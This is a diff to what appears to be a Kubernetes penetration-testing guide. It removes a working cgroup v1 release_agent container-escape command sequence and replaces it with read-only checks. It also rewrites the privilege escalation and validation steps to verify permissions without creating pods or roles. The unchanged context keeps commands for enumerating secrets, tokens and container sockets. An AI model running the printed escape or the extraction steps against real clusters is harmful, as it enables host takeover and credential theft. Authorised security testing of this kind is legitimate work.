@@ -84,13 +84,8 @@ cat /proc/1/status | grep -i cap
 ls /proc/*/cmdline 2>/dev/null | head -20
 # Check for mounted sockets
 ls -la /var/run/docker.sock /run/containerd/containerd.sock 2>/dev/null
-# cgroup v1 release_agent escape (privileged + CAP_SYS_ADMIN)
-mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
-echo 1 > /tmp/cgrp/x/notify_on_release
-host_path=$(sed -n 's/.*upperdir=\([^,]*\).*/\1/p' /etc/mtab)
-echo "$host_path/exploit.sh" > /tmp/cgrp/release_agent
-echo '#!/bin/sh' > /exploit.sh && echo "ps aux > $host_path/out" >> /exploit.sh && chmod +x /exploit.sh
-sh -c 'echo $$ > /tmp/cgrp/x/cgroup.procs'
+# Conditions for a cgroup v1 release_agent escape; it changes the node, so never run one
+grep cgroup /proc/mounts; cat /proc/self/attr/current
 ```
 
 ### Network Policy Gaps
@@ -183,13 +178,13 @@ kubectl get pods -o json | jq '.items[].spec.containers[].image' | grep ':latest
 5. **Inspect workloads** - Check securityContext, hostPID/hostNetwork, volume mounts, and image tags
 6. **Test network reach** - From compromised pod, probe other pods, services, metadata endpoints, and external hosts
 7. **Extract secrets** - Enumerate secrets, env vars, mounted tokens, and Helm release values
-8. **Escalate** - Chain findings: SA token + permissive RBAC -> create privileged pod -> node access -> cluster-admin
+8. **Escalate on paper** - SA token + permissive RBAC -> privileged pod -> node access -> cluster-admin: show each right with `kubectl auth can-i`, create no pod, role or binding
 9. **Benchmark** - Run `kube-bench` for CIS compliance, `kubesec` for workload hardening scores, `trivy` for image CVEs
 
 ## Validation
 
-1. Prove access to resources beyond intended scope (cross-namespace secret read, exec into another team's pod)
-2. Demonstrate privilege escalation path from initial access to elevated permissions (SA token -> cluster-admin)
+1. Prove access to resources beyond intended scope (cross-namespace secret read, one command that reads in another team's pod)
+2. Show the privilege escalation path, right by right, from initial access to elevated permissions (SA token -> cluster-admin)
 3. Show actual credential extraction (token, kubeconfig) and verify it grants claimed access level
 4. For container escapes, demonstrate host filesystem read or host process visibility without destructive actions
 5. Confirm NetworkPolicy gaps by showing successful cross-namespace or metadata endpoint connections
